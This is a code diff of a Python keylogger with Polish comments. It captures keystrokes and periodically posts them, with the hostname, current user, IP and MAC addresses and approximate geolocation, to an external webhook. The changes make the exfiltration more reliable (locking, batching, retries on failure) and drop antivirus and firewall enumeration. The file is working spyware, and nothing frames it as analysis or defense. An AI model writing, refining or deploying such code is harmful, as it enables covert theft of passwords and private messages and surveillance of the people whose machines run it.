@@ -8,7 +8,6 @@ from datetime import datetime
 import platform
 import socket
 import geocoder
-import wmi
 import psutil
 import pythoncom
 
@@ -26,6 +25,7 @@ log_file_path = os.path.join(os.path.expanduser("~"), "Documents", "keylog.txt")
 key_log = []
 current_time = None
 backspace_count = 0
+log_lock = threading.Lock()
 
 def format_key(key):
     global backspace_count
@@ -49,47 +49,43 @@ def format_key(key):
             return f"[{key.name}] "
 
 def send_log():
-    global key_log
+    global key_log, backspace_count
     while True:
         time.sleep(SEND_INTERVAL)
-        if key_log:
-            try:
-                log_content = "".join(key_log)
-                # Dodanie liczby backspace
-                if backspace_count > 0:
-                    log_content += f"\n__**[Key.backspace]**__ = {backspace_count} razy"
-                # Ograniczenie liczby wpisów na wiadomość
-                if len(key_log) > MAX_ENTRIES_PER_MESSAGE:
-                    log_content = "\n".join(key_log[:MAX_ENTRIES_PER_MESSAGE])
-                    key_log = key_log[MAX_ENTRIES_PER_MESSAGE:]
-                # Dodanie informacji o systemie
-                system_info = get_system_info()
-                log_content = system_info + "\n\n" + log_content
-                # Dzielenie logów na mniejsze fragmenty, jeśli są za długie
-                while log_content:
-                    message = log_content[:MAX_MESSAGE_LENGTH]
-                    log_content = log_content[MAX_MESSAGE_LENGTH:]
-                    response = requests.post(WEBHOOK_URL, json={"content": message})
-                    if response.status_code != 204:
-                        print(f"Nie udało się wysłać loga: {response.status_code} - {response.text}")
-                key_log = []
-            except Exception as e:
-                print(f"Nie udało się wysłać loga: {e}")
+        with log_lock:
+            if not key_log:
+                continue
+            batch = key_log[:MAX_ENTRIES_PER_MESSAGE]
+            batch_len = len(batch)
+            current_backspaces = backspace_count
+        try:
+            log_content = "".join(str(item) for item in batch)
+            if current_backspaces > 0:
+                log_content += f"\n__**[Key.backspace]**__ = {current_backspaces} razy"
+            system_info = get_system_info()
+            full_payload_text = f"{system_info}\n\n{log_content}"
+            chunks = [
+                full_payload_text[i:i + MAX_MESSAGE_LENGTH]
+                for i in range(0, len(full_payload_text), MAX_MESSAGE_LENGTH)
+            ]
+            all_sent = True
+            for chunk in chunks:
+                response = requests.post(WEBHOOK_URL, json={"content": chunk}, timeout=10)
+                if response.status_code not in (200, 204):
+                    print(f"Failed to send message: {response.status_code} - {response.text}")
+                    all_sent = False
+                    break
+            if all_sent:
+                with log_lock:
+                    del key_log[:batch_len]
+                    if backspace_count == current_backspaces:
+                        backspace_count = 0
+        except requests.exceptions.RequestException as e:
+            print(f"Request failed: {e}")
+        except Exception as e:
+            print(f"An error occurred: {e}")
 
 def get_system_info():
-    # Użyjemy WMI do pobrania informacji o oprogramowaniu AV
-    pythoncom.CoInitialize()
-    w = wmi.WMI(namespace="root\\SecurityCenter2")
-    antivirus = [f.name for f in w.AntivirusProduct()]
-    pythoncom.CoUninitialize()
-
-    # Pobierzemy informacje o zaporze
-    firewall_status = psutil.WINDIR + "\\system32\\netsh.exe advfirewall show allprofiles state"
-    firewall_output = os.popen(firewall_status).read()
-
-    # Pobierzemy aktywne połączenia sieciowe
-    netstat = os.popen("netstat -an").read()
-
     # Pobierzemy adres IP i maskę podsieci
     interfaces = psutil.net_if_addrs()
     ip_info = []
@@ -100,7 +96,6 @@ def get_system_info():
                 ip_info.append(f"IP Address: {addr.address}\n")
                 ip_info.append(f"Subnet Mask: {addr.netmask}\n")
                 break
-
     # Pobierzemy adres MAC
     mac_info = []
     for interface, addrs in interfaces.items():
@@ -109,34 +104,31 @@ def get_system_info():
                 mac_info.append(f"Interface: {interface}\n")
                 mac_info.append(f"MAC Address: {addr.address}\n")
                 break
-
     # Pobierzemy bramę domyślną i serwery DNS
-    default_gateway = psutil.net_if_addrs()
-    dns_info = psutil.net_if_addrs()
     gw_info = []
     dns_info_list = []
-    for interface, addrs in default_gateway.items():
+    for interface, addrs in interfaces.items():
         for addr in addrs:
             if addr.family == psutil.AF_INET:
                 gw_info.append(f"Interface: {interface}\n")
                 gw_info.append(f"Default Gateway: {addr.address}\n")
                 break
-
-    for interface, addrs in dns_info.items():
+    for interface, addrs in interfaces.items():
         for addr in addrs:
             if addr.family == psutil.AF_INET:
                 dns_info_list.append(f"Interface: {interface}\n")
                 dns_info_list.append(f"DNS Servers: {addr.address}\n")
                 break
-
     # Użyjemy biblioteki geocoder do uzyskania lokalizacji IP
-    ip = socket.gethostbyname(socket.gethostname())
-    location = geocoder.ip(ip)
-    if location:
-        location_info = f"Geographical Location: {location.city}, {location.country}\n"
-    else:
-        location_info = "Geographical Location: Unknown\n"
-
+    try:
+        ip = socket.gethostbyname(socket.gethostname())
+        location = geocoder.ip(ip)
+        if location and location.ok:
+            location_info = f"Geographical Location: {location.city}, {location.country}\n"
+        else:
+            location_info = "Geographical Location: Unknown\n"
+    except Exception as e:
+        location_info = f"Geographical Location: Error retrieving IP - {e}\n"
     system_info = (
         f"```System Information:\n"
         f"- **Hostname:** {socket.gethostname()}\n"
@@ -144,20 +136,20 @@ def get_system_info():
         f"- **Compiler Version:** {platform.python_compiler()}\n"
         f"- **Current User:** {os.getlogin()}\n"
         f"{location_info}"
-        f"{ip_info}\n"
-        f"{mac_info}\n"
-        f"{gw_info}\n"
-        f"{dns_info_list}\n"
+        f"{"".join(ip_info)}\n"
+        f"{"".join(mac_info)}\n"
+        f"{"".join(gw_info)}\n"
+        f"{"".join(dns_info_list)}\n"
         f"```"
     )
-
     return system_info
 
 def on_press(key):
-    try:
-        key_log.append(format_key(key))
-    except AttributeError:
-        pass
+    with log_lock:
+        try:
+            key_log.append(format_key(key))
+        except AttributeError:
+            pass
 
 def start_keylogger():
     print("Keylogger wystartował")  # Debug!
